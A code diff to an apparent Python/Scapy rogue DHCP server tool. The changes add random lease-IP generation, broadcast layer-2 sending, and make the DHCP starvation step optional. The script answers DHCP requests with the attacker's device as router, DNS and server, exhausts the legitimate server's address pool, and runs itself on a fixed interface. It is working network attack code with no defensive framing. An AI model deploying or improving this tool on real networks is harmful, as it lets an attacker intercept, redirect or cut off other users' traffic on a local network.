@@ -1,7 +1,7 @@
-from scapy.layers.inet import IP, UDP
+from scapy.layers.inet import IP, UDP, Ether
 from scapy.layers.dhcp import DHCP, BOOTP
 from scapy.all import conf, get_if_hwaddr, AsyncSniffer
-from scapy.sendrecv import sr1, sniff, send
+from scapy.sendrecv import sr1, sniff, send, sendp
 from utils import utilities, config 
 import rogue.utils.rogue_config as rogue_config
 import random
@@ -26,6 +26,18 @@ def generate_random_mac():
     mac[0] &= 0xFE 
     #make it a mac string
     return ":".join(f"{byte:02x}" for byte in mac)
+
+
+def generate_random_ip(net_object, excluded_ips, mac, host_dict):
+    available_ips = net_object.num_addresses - 2
+    offered_ip = ""
+    while offered_ip == "" or offered_ip in excluded_ips:
+        random_index = random.randint(1,available_ips)
+        offered_ip = net_object[random_index]
+    host_dict[mac] = offered_ip
+    excluded_ips.add(offered_ip)
+    return offered_ip
+
 
 def update_starve_targets(acknowledgements, host_list):
     successful_acks = 0
@@ -258,8 +270,10 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
     def handle_response(packet):
         if not packet.haslayer(DHCP) or not packet.haslayer(BOOTP):
             return 
-        if packet[BOOTP].chaddr in random_leases_copy: 
+        #Make sure we're not processing any of our starvation dummies or their responses 
+        if starve and packet[BOOTP].chaddr in random_leases_copy: 
             return
+        
         base_layer = Ether(dst="ff:ff:ff:ff:ff:ff")/IP(dst="0.0.0.0")/UDP(sport=67, dport=68)/BOOTP(siaddr=server_ip, htype=2, hlen=6)
         dhcp_layer = DHCP(options=[
                 ("message-type", ""),
@@ -313,5 +327,6 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
         utilities.print_info("Ctrl+C detected, closing gracefully...")
     finally:
         sock.close()
-        starve_thread.join()
+        if starve:
+            starve_thread.join()
 start_rogue_dhcp(interface="enp0s13f0u1")
